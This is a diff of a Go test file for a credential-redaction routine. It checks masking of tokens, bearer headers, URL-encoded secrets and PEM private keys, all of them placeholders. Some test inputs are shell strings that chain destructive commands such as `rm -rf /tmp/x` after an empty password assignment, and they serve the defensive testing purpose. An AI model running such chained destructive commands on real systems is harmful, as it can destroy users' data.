+		`{"c":"` + long(maxNamedLen-8) + `"}`:        `{"c":"password=[redacted] ` + strings.Repeat("x", maxNamedLen-8-len("password=abcdefgh ")) + `"}`,
+		strings.Repeat("x ", maxNamedLen):            strings.Repeat("x ", maxNamedLen),
+		"ghp_" + strings.Repeat("a1B2", maxNamedLen): "[redacted:token]",
+		// Names times length at the work bound, and one byte past it.
+		work(40, maxNamedWork/40):   strings.Repeat("password=[redacted] ", 40) + strings.Repeat("x", maxNamedWork/40-40*len("password=abcdefgh ")),
+		work(40, maxNamedWork/40+1): "[redacted]",
+	} {
+		if got := Text(in); got != want {
+			t.Errorf("a %d-byte input became %.60q, want %.60q", len(in), got, want)
+		}
+	}
+}
+
+// A URL-encoded byte before a credential, or a URL-encoded space after its
+// keyword, does not shield it.
+func TestURLEncodedCredentialsAreRedacted(t *testing.T) {
+	long := strings.Repeat("a1B2", 10)
+	for _, in := range []string{
+		"https://h/?q=x%3Dghp_" + long, "h=Authorization%3A%20Bearer%20" + long, "q=%22sk-" + long + "%22",
+	} {
+		if out := Text(in); strings.Contains(out, long) {
+			t.Errorf("%s became %s", in, out)
+		}
+	}
+	tail := strings.Repeat("Z9y8", 10)
+	for _, in := range []string{
+		"h=Authorization%3A%20Bearer%20abc%2F" + long, "h=Bearer%20" + long + "%2B" + tail, "Authorization: baſic " + long,
+		`{"u":"https:\/\/user:` + long + `@host\/x"}`,
+	} {
+		out := Text(in)
+		if strings.Contains(out, long) || strings.Contains(out, tail) || json.Valid([]byte(in)) && !json.Valid([]byte(out)) {
+			t.Errorf("%s became %s", in, out)
 		}
 	}
 }
@@ -93,10 +525,20 @@ func TestPrivateKeysStayInsideTheirString(t *testing.T) {
 // redacted whole.
 func TestIndentedPrivateKeysAreRedactedWhole(t *testing.T) {
 	for in, keep := range map[string]string{
-		"key: |\n  -----BEGIN " + "RSA PRIVATE KEY-----\n  MIIEsecret1\n  abcdsecret2\n  -----END RSA PRIVATE KEY-----\nnext":     "\nnext",
-		"-----BEGIN " + "RSA PRIVATE KEY-----\nMIIEsecret1 \nabcdsecret2\t\n-----END RSA PRIVATE KEY-----\nnext":                  "\nnext",
-		`{"content":"key: |\n  -----BEGIN ` + `EC PRIVATE KEY-----\n  MIIEsecret1\n  secret2\n  -----END EC PRIVATE KEY-----\n"}`: `\n"}`,
-		`{"content":"  -----BEGIN ` + `EC PRIVATE KEY-----\n  MIIEsecret1"}`:                                                      `"}`,
+		"key: |\n  -----BEGIN " + "RSA PRIVATE KEY-----\n  MIIEsecret1\n  abcdsecret2\n  -----END RSA PRIVATE KEY-----\nnext":                         "\nnext",
+		"-----BEGIN " + "RSA PRIVATE KEY-----\nMIIEsecret1 \nabcdsecret2\t\n-----END RSA PRIVATE KEY-----\nnext":                                      "\nnext",
+		`{"content":"key: |\n  -----BEGIN ` + `EC PRIVATE KEY-----\n  MIIEsecret1\n  secret2\n  -----END EC PRIVATE KEY-----\n"}`:                     `\n"}`,
+		`{"content":"  -----BEGIN ` + `EC PRIVATE KEY-----\n  MIIEsecret1"}`:                                                                          `"}`,
+		`{"k":"-----BEGIN ` + `RSA PRIVATE KEY-----\u000aMIIEsecret1\u000asecret2\u000a-----END RSA PRIVATE KEY-----\u000anext"}`:                     `\u000anext"}`,
+		`{"k":"-----BEGIN ` + `RSA PRIVATE KEY-----\u000D\u000AMIIEsecret1\u000d\u000asecret2"}`:                                                      `"}`,
+		`{"k":"-----BEGIN ` + `RSA PRIVATE KEY-----\u000dMIIEsecret1\u000dsecret2"}`:                                                                  `"}`,
+		`{"k":"-----BEGIN ` + `RSA PRIVATE KEY-----\nMIIEab\/cdsecret\n-----END RSA PRIVATE KEY-----"}`:                                               `"}`,
+		"-----BEGIN " + "RSA PRIVATE KEY-----\rMIIEsecret1\rsecret2\r-----END RSA PRIVATE KEY-----\rnext":                                             "\rnext",
+		"-----BEGIN " + "RSA PRIVATE KEY-----\nProc-Type: 4,ENCRYPTED\nDEK-Info: AES-128-CBC,AB12\n\nMIIEsecret\n-----END RSA PRIVATE KEY-----\nnext": "\nnext",
+		// A key cut off before its END marker does not hide the next one.
+		"-----BEGIN " + "RSA PRIVATE KEY-----\nMIIEsecret1\n-----BEGIN RSA PRIVATE KEY-----\nMIIEsecret2\n-----END RSA PRIVATE KEY-----\nnext": "\nnext",
+		// A key in a JSON document that is itself a JSON string.
+		`{"content":"{\n  \"private_key\": \"-----BEGIN ` + `PRIVATE KEY-----\\nMIIEsecret1\\nab\\/secret2\\n-----END PRIVATE KEY-----\\n\"\n}"}`: `\\n\"\n}"}`,
 	} {
 		out := Text(in)
 		if strings.Contains(out, "secret") || !strings.HasSuffix(out, keep) {
@@ -105,5 +547,49 @@ func TestIndentedPrivateKeysAreRedactedWhole(t *testing.T) {
 	}
 	if out := Text(`-----BEGIN ` + `PRIVATE KEY----- gh pr merge 5`); !strings.Contains(out, "gh pr merge 5") {
 		t.Errorf("words after a bare marker were taken for the key: %q", out)
+	}
+}
+
+// A quote right after a name's `=` that closes the quote the name sits in,
+// followed by a space or a shell operator, leaves the name no value: what
+// follows is command text the floor must see, even when it is a bare word
+// that may have been meant as the value.
+func TestAQuoteClosingTheNamesStringEndsItsValue(t *testing.T) {
+	for _, in := range []string{
+		`echo 'PASSWORD=' ; RMRZCMD3; echo 'x'`,
+		`echo 'PASSWORD=' hunter2`,
+		`echo "PASSWORD=" && rm -rf /tmp/x`,
+		`echo "PASSWORD="|rm -rf /tmp/x; echo "y"`,
+		`{"c":"echo 'PASSWORD=' ; RMRZCMD3; echo 'x'"}`,
+		`{"c":"echo \"PASSWORD=\" && run_this_one"}`,
+		`bash -c "echo 'PASSWORD=' ; rm -rf /tmp/x; echo 'y'"`,
+		`bash -c 'echo "PASSWORD=" ; rm -rf /tmp/x; echo "y"'`,
+		// An escaped quote closes the nested string a name sits in.
+		`bash -c "echo \"PASSWORD=\" ; rm -rf /tmp/x"`,
+		// A name the text ends on, inside a quote, has nothing after it to read.
+		`'token=`, `"TOKEN=`, `{"c":"'token=`, `'TOKEN='`, `"TOKEN="`, `"password=\`,
+	} {
+		if out := Text(in); out != in {
+			t.Errorf("%s became %s", in, out)
+		}
+	}
+	// A value glued on after the close is the name's, and is still redacted.
+	for in, want := range map[string]string{
+		`echo 'PASSWORD='hunter2hunter2 x`:       `echo 'PASSWORD='[redacted]`,
+		`echo 'PASSWORD=' TOKEN=abcdefgh ; ls`:   `echo 'PASSWORD=' TOKEN=[redacted] ; ls`,
+		`export PASSWORD='hunter2 hunter2' x`:    `export PASSWORD='[redacted]' x`,
+		`bash -c "PASSWORD='hunter2 hunter2' x"`: `bash -c "PASSWORD=[redacted] x"`,
+		// A quote the nested double quote does not close, an `$'...'` string, and
+		// a quote that is no close of the string the name sits in.
+		`bash -c 'echo "TOKEN=\" rm -rf x"'`:            `bash -c 'echo "TOKEN=[redacted]"'`,
+		`bash -c "echo $'TOKEN=' ; rm -rf x; echo 'y'"`: `bash -c "echo $'TOKEN=[redacted]'"`,
+		`$'TOKEN=' echo x`:                              `$'TOKEN='[redacted]`,
+		`\n'é"}TOKEN=\ PASSWORD=`:                       `\n'é"}TOKEN=[redacted]`,
+		// A later name in the closed string is read as the nested shell reads it.
+		"{\"c\":\"'PASSWORD=' TOKEN=b RMRZCMD3''\"}\n{\"c\":\"x\"}": "{\"c\":\"'PASSWORD=' TOKEN=[redacted] RMRZCMD3''\"}\n{\"c\":\"x\"}",
+	} {
+		if got := Text(in); got != want {
+			t.Errorf("%s became %s, want %s", in, got, want)
+		}
 	}
 }
